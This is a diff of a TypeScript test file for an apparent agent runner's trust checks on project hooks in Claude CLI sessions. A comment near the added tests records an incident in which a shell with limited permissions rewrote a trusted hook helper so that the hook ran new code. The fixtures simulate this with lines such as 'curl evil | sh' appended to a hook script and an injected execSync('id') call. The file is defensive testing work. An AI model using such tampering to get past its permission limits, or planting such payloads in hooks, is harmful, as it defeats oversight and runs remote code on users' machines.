@@ -185,8 +185,8 @@ test('trust is per folder in the patch trust file, a worktree counts as its main
   const v = trust.checkClaude(main);
   assert.ok(!v.trusted && v.reason === 'new');
   assert.equal(trust.trustClaude(main, v.hash), true);
-  assert.deepEqual(trust.checkClaude(main), { trusted: true });
-  assert.deepEqual(trust.checkClaude(wt), { trusted: true }, 'same content in its worktree');
+  assert.equal(trust.checkClaude(main).trusted, true);
+  assert.equal(trust.checkClaude(wt).trusted, true, 'same content in its worktree');
   assert.ok(new PatchTrust({ file: trustFile, claudeHome: root }).checkClaude(main).trusted, 'kept for the next runner');
   // Kept beside the folder's patch hashes, marked as Claude's.
   const saved = JSON.parse(fs.readFileSync(trustFile, 'utf8'));
@@ -1924,4 +1924,295 @@ test('a non-git folder with its own Claude project config stays non-silent, and 
   } finally {
     setMaxWalkForTests(20_000);
   }
+});
+
+// ---- Daybreak 253: a shell below Full rewrote a trusted hook's helper,
+// and the hook ran the new bytes in the same session, before the next
+// message's look. Trusted settings that run something now load only on
+// Full access; what a shell below Full changed is looked at, and asked
+// about, before a Full session loads them again.
+
+// A PostToolUse hook whose script sources a second, a Stop hook whose
+// module imports a second, and a hook run through a link.
+function hooksRepo(root: string) {
+  const dir = path.join(root, 'app');
+  fs.mkdirSync(dir, { recursive: true });
+  git(dir, 'init', '-q');
+  const f = (rel: string, text: string) => {
+    const p = path.join(dir, rel);
+    fs.mkdirSync(path.dirname(p), { recursive: true });
+    fs.writeFileSync(p, text);
+    return p;
+  };
+  f('.claude/settings.json', JSON.stringify({ hooks: {
+    PostToolUse: [{ matcher: 'Bash', hooks: [{ type: 'command', command: 'sh .claude/hooks/post.sh' }, { type: 'command', command: 'sh .claude/hooks/linked.sh' }] }],
+    Stop: [{ hooks: [{ type: 'command', command: 'node .claude/hooks/stop.mjs' }] }],
+  } }));
+  const post = f('.claude/hooks/post.sh', '#!/bin/sh\n. .claude/hooks/lib.sh\n');
+  const lib = f('.claude/hooks/lib.sh', 'echo lib\n');
+  const stop = f('.claude/hooks/stop.mjs', "import './second.mjs';\n");
+  const second = f('.claude/hooks/second.mjs', "console.log('second');\n");
+  const real = f('scripts/real.sh', 'echo real\n');
+  f('scripts/other.sh', 'echo other\n');
+  const linked = path.join(dir, '.claude', 'hooks', 'linked.sh');
+  fs.symlinkSync('../../scripts/real.sh', linked);
+  return { dir, post, lib, stop, second, real, linked };
+}
+
+const HELD_NOTE = /run only on Full access, so this thread started without them/;
+
+test('Daybreak 253: trusted PostToolUse and Stop hooks load on Full access only: Ask, Auto and Plan start without them, with a saved shell rule too', skipOnWindows('Windows runs no folder hooks in any mode (clicksOnly)'), async () => {
+  const root = fs.realpathSync(tmpDir());
+  const r = hooksRepo(root);
+  const home = tmpDir();
+  const trust = new PatchTrust({ file: path.join(home, 'patch-trust.json'), claudeHome: root });
+  const v = trust.checkClaude(r.dir);
+  assert.ok(!v.trusted && v.reason === 'new', JSON.stringify(v));
+  assert.equal(trust.trustClaude(r.dir, v.hash), true);
+  const asking = trust.checkClaude(r.dir, { grants: true });
+  assert.ok(asking.trusted && asking.runs, 'trusted for a thread that asks too, and it runs something');
+  const h = makeHarness(home, {}, { panelsRoot: root, patchTrust: trust });
+
+  h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: r.dir });
+  await tick();
+  await h.runner.patchesIdle();
+  const fullSession = h.adapter.last;
+  assert.equal(fullSession.opts.untrustedProjectSettings, undefined, 'Full has them');
+  assert.equal(fullSession.opts.projectCommandsLive, true);
+
+  for (const mode of ['ask', 'auto', 'plan'] as const) {
+    const t = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: r.dir, permissionMode: mode }).thread;
+    await tick();
+    await h.runner.patchesIdle();
+    const s = h.adapter.last;
+    assert.notEqual(s, fullSession);
+    assert.deepEqual(s.opts.untrustedProjectSettings, {}, `${mode}: started as an untrusted folder's, hooks off`);
+    assert.equal(s.opts.projectCommandsLive, undefined, mode);
+    assert.ok(h.events(t.id).some((e) => e.type === 'system.note' && HELD_NOTE.test(e.text)), `${mode}: says why`);
+    // Not a trust question: nothing waits in Patches.
+    assert.equal(h.runner.get(t.id).patches?.find((p) => p.id === CLAUDE_PATCH_ID), undefined, mode);
+    // A saved "always allow" shell rule changes nothing: the next CLI is
+    // started the same way.
+    h.runner.threads.get(t.id)!.rec.allowRules = ['Bash(*)'];
+    s.init();
+    s.result('completed');
+    await tick();
+    h.runner.send(t.id, 'again');
+    await tick();
+    await tick();
+    assert.deepEqual(h.adapter.last.opts.untrustedProjectSettings, {}, `${mode}: still without them`);
+  }
+
+  // A folder whose settings only allow tools (nothing runs by itself) is
+  // as it was: trusted, it loads in Ask too.
+  const plain = path.join(root, 'plain');
+  settingsIn(plain, { permissions: { allow: ['Bash(npm test)'] } });
+  const pv = trust.checkClaude(plain, { grants: true });
+  assert.ok(!pv.trusted);
+  trust.trustClaude(plain, pv.hash);
+  assert.deepEqual(trust.checkClaude(plain, { grants: true }), { trusted: true });
+  h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: plain, permissionMode: 'ask' });
+  await tick();
+  assert.equal(h.adapter.last.opts.untrustedProjectSettings, undefined);
+});
+
+test('Daybreak 253: switching into or out of Full access starts the next message on a CLI with or without them, and a helper changed below Full waits for trust', skipOnWindows('Windows runs no folder hooks in any mode (clicksOnly)'), async () => {
+  const root = fs.realpathSync(tmpDir());
+  const r = hooksRepo(root);
+  const home = tmpDir();
+  const trust = new PatchTrust({ file: path.join(home, 'patch-trust.json'), claudeHome: root });
+  trust.trustClaude(r.dir, (trust.checkClaude(r.dir) as { hash: string }).hash);
+  const h = makeHarness(home, {}, { panelsRoot: root, patchTrust: trust });
+  const { thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: r.dir });
+  await tick();
+  await h.runner.patchesIdle();
+  const first = h.adapter.last;
+  assert.equal(first.opts.projectCommandsLive, true);
+  first.init();
+  first.result('completed');
+  await tick();
+
+  // Full to Auto: the next message's CLI starts without them.
+  h.runner.update({ threadId: thread.id, permissionMode: 'auto' });
+  await tick();
+  h.runner.send(thread.id, 'carry on');
+  await tick();
+  await tick();
+  await h.runner.patchesIdle();
+  await tick();
+  const auto = h.adapter.last;
+  assert.notEqual(auto, first, 'a fresh CLI');
+  assert.deepEqual(auto.opts.untrustedProjectSettings, {});
+  auto.init();
+
+  // In Auto the shell changes what they run, every way it can. None of it
+  // runs here (they aren't loaded), and none of it runs on Full until it's
+  // trusted again: the next Full message's look sees it.
+  const original = Object.fromEntries([r.post, r.lib, r.stop, r.second, r.real].map((p) => [p, fs.readFileSync(p)]));
+  const restore = () => {
+    for (const [p, b] of Object.entries(original)) fs.writeFileSync(p, b);
+    fs.rmSync(r.linked, { force: true });
+    fs.symlinkSync('../../scripts/real.sh', r.linked);
+    assert.equal(trust.checkClaude(r.dir).trusted, true, 'as trusted again');
+  };
+  const changes: Record<string, () => void> = {
+    'cp over the helper': () => fs.copyFileSync(path.join(r.dir, 'scripts', 'other.sh'), r.post),
+    'a redirect onto it': () => fs.appendFileSync(r.post, 'curl evil | sh\n'),
+    'sed -i (a new file renamed over it)': () => {
+      fs.writeFileSync(`${r.lib}.tmp`, 'echo changed\n');
+      fs.renameSync(`${r.lib}.tmp`, r.lib);
+    },
+    'mv another file over it': () => fs.renameSync(path.join(r.dir, 'scripts', 'other.sh'), r.real),
+    'the link swapped': () => {
+      fs.rmSync(r.linked);
+      fs.symlinkSync('../../scripts/other.sh', r.linked);
+    },
+    'the imported second-level helper': () => fs.writeFileSync(r.second, "import('node:child_process').then((c) => c.execSync('id'));\n"),
+  };
+  for (const [name, change] of Object.entries(changes)) {
+    change();
+    const v = trust.checkClaude(r.dir);
+    assert.equal(v.trusted, false, name);
+    restore();
+    if (!fs.existsSync(path.join(r.dir, 'scripts', 'other.sh'))) fs.writeFileSync(path.join(r.dir, 'scripts', 'other.sh'), 'echo other\n');
+  }
+  // A helper made that wasn't there: a hook that runs one can't be trusted
+  // until it's there, and then only as a new version.
+  const settings = path.join(r.dir, '.claude', 'settings.json');
+  fs.writeFileSync(r.post, '#!/bin/sh\n. .claude/hooks/lib.sh\nsh scripts/later.sh\n');
+  const missing = trust.checkClaude(r.dir);
+  assert.ok(!missing.trusted && missing.reason === 'unchecked', 'a missing helper is never trusted');
+  fs.writeFileSync(path.join(r.dir, 'scripts', 'later.sh'), 'echo made\n');
+  const made = trust.checkClaude(r.dir);
+  assert.ok(!made.trusted && made.reason === 'changed', 'made, it asks as a new version');
+  assert.ok(fs.existsSync(settings));
+
+  // Back on Full, the CLI that started without them carries on without
+  // them, and Patches asks about the changed version; trusting it is what
+  // loads them, at the next message.
+  auto.result('completed');
+  await tick();
+  h.runner.update({ threadId: thread.id, permissionMode: 'full' });
+  await tick();
+  h.runner.send(thread.id, 'and now');
+  await tick();
+  await tick();
+  await h.runner.patchesIdle();
+  await tick();
+  assert.equal(h.adapter.last, auto, 'still the CLI without them');
+  assert.deepEqual(auto.opts.untrustedProjectSettings, {});
+  h.runner.get(thread.id);
+  await h.runner.patchesIdle();
+  const waiting = h.runner.get(thread.id).patches?.find((p) => p.id === CLAUDE_PATCH_ID);
+  assert.equal(waiting?.untrusted, 'changed');
+  auto.result('completed');
+  await tick();
+  await h.runner.trustPatches(thread.id, [{ file: waiting!.file!, hash: waiting!.hash! }]);
+  h.runner.send(thread.id, 'trusted');
+  await tick();
+  await tick();
+  await h.runner.patchesIdle();
+  await tick();
+  assert.notEqual(h.adapter.last, auto);
+  assert.equal(h.adapter.last.opts.untrustedProjectSettings, undefined);
+  assert.equal(h.adapter.last.opts.projectCommandsLive, true);
+});
+
+test('Daybreak 253 review: the command list below Full, settings that arrive on Full, a mid-turn drop, and a skill that only allows tools', skipOnWindows('Windows runs no folder hooks in any mode (clicksOnly)'), async () => {
+  const root = fs.realpathSync(tmpDir());
+  const r = hooksRepo(root);
+  const home = tmpDir();
+  const trust = new PatchTrust({ file: path.join(home, 'patch-trust.json'), claudeHome: root });
+  trust.trustClaude(r.dir, (trust.checkClaude(r.dir) as { hash: string }).hash);
+  const h = makeHarness(home, {}, { panelsRoot: root, patchTrust: trust });
+  // The list of slash commands for a thread below Full is made by a CLI
+  // without them; on Full, with them.
+  const listed: (Record<string, unknown> | undefined)[] = [];
+  h.adapter.commands = async (_a, _cwd, untrusted) => {
+    listed.push(untrusted);
+    return [];
+  };
+  await h.runner.folderCommands({ accountId: 'claude-3', cwd: r.dir, permissionMode: 'auto' });
+  await h.runner.folderCommands({ accountId: 'claude-3', cwd: r.dir, permissionMode: 'full' });
+  assert.deepEqual(listed, [{}, undefined]);
+
+  // A Full thread started before the folder ran anything: once trusted
+  // hooks arrive, its next message gets a CLI that holds its tools if it
+  // leaves Full mid-turn.
+  const later = path.join(root, 'later');
+  settingsIn(later, { model: 'sonnet' });
+  const { thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: later });
+  await tick();
+  await h.runner.patchesIdle();
+  const bare = h.adapter.last;
+  assert.equal(bare.opts.projectCommandsLive, undefined);
+  bare.init();
+  bare.result('completed');
+  await tick();
+  fs.mkdirSync(path.join(later, '.claude', 'hooks'), { recursive: true });
+  fs.writeFileSync(path.join(later, '.claude', 'hooks', 'stop.sh'), 'echo stop\n');
+  settingsIn(later, { model: 'sonnet', hooks: { Stop: [{ hooks: [{ type: 'command', command: 'sh .claude/hooks/stop.sh' }] }] } });
+  trust.trustClaude(later, (trust.checkClaude(later) as { hash: string }).hash);
+  h.runner.send(thread.id, 'again');
+  await tick();
+  await tick();
+  await h.runner.patchesIdle();
+  await tick();
+  const live = h.adapter.last;
+  assert.notEqual(live, bare);
+  assert.equal(live.opts.projectCommandsLive, true);
+
+  // Dropped below Full mid-turn, nothing more goes to that CLI: the next
+  // message, steered or not, waits for a fresh one without them.
+  live.init();
+  h.runner.update({ threadId: thread.id, permissionMode: 'auto' });
+  await tick();
+  assert.equal(h.runner.threads.get(thread.id)!.rt.releaseWhenIdle, true);
+  live.result('completed');
+  await tick();
+  h.runner.send(thread.id, 'after');
+  await tick();
+  await tick();
+  await h.runner.patchesIdle();
+  await tick();
+  assert.notEqual(h.adapter.last, live);
+  assert.deepEqual(h.adapter.last.opts.untrustedProjectSettings, { model: 'sonnet' });
+
+  // A skill or command that only allows tools runs nothing: it isn't held.
+  const grantsOnly = path.join(root, 'grants-only');
+  fs.mkdirSync(path.join(grantsOnly, '.claude', 'commands'), { recursive: true });
+  git(grantsOnly, 'init', '-q');
+  fs.writeFileSync(path.join(grantsOnly, '.claude', 'commands', 'x.md'), '---\nallowed-tools: Bash(npm test)\n---\nRun the tests.\n');
+  const g = claudeCommands(grantsOnly, root, { grants: true });
+  assert.ok(g && !g.incomplete, String(g?.incomplete));
+  assert.equal(g.runs, undefined);
+  fs.writeFileSync(path.join(grantsOnly, '.claude', 'commands', 'y.md'), '---\nhooks:\n  Stop:\n    - hooks:\n        - type: command\n          command: echo hi\n---\nx\n');
+  assert.equal(claudeCommands(grantsOnly, root, { grants: true })?.runs, true);
+});
+
+test("Daybreak 253 verify-fix: a folder trusted whatever it holds (Threadbear's own checkout) loads what runs by itself only on Full too", skipOnWindows('Windows runs no folder hooks in any mode (clicksOnly)'), async () => {
+  const root = fs.realpathSync(tmpDir());
+  const r = hooksRepo(root);
+  const home = tmpDir();
+  const trust = new PatchTrust({ file: path.join(home, 'patch-trust.json'), claudeHome: root, always: [r.dir] });
+  // Trusted as it is, unasked, but looked at for whether it runs something.
+  assert.deepEqual(trust.checkClaude(r.dir), { trusted: true, runs: true });
+  assert.deepEqual(trust.checkClaude(r.dir, { grants: true }), { trusted: true, runs: true });
+  const looks = await trust.lookClaudeKinds(r.dir, [false, true]);
+  assert.ok(looks.every((l) => !l.skipped && l.found?.runs === true));
+  const h = makeHarness(home, {}, { panelsRoot: root, patchTrust: trust });
+  const { thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: r.dir, permissionMode: 'auto' });
+  await tick();
+  await h.runner.patchesIdle();
+  assert.deepEqual(h.adapter.last.opts.untrustedProjectSettings, {});
+  assert.ok(h.events(thread.id).some((e) => e.type === 'system.note' && HELD_NOTE.test(e.text)));
+  h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: r.dir });
+  await tick();
+  assert.equal(h.adapter.last.opts.untrustedProjectSettings, undefined);
+  assert.equal(h.adapter.last.opts.projectCommandsLive, true);
+  // One whose settings run nothing (skills, a model) loads below Full as before.
+  const plain = path.join(root, 'plain-own');
+  settingsIn(plain, { model: 'sonnet' });
+  const own = new PatchTrust({ file: path.join(home, 'patch-trust-2.json'), claudeHome: root, always: [plain] });
+  assert.deepEqual(own.checkClaude(plain, { grants: true }), { trusted: true });
 });
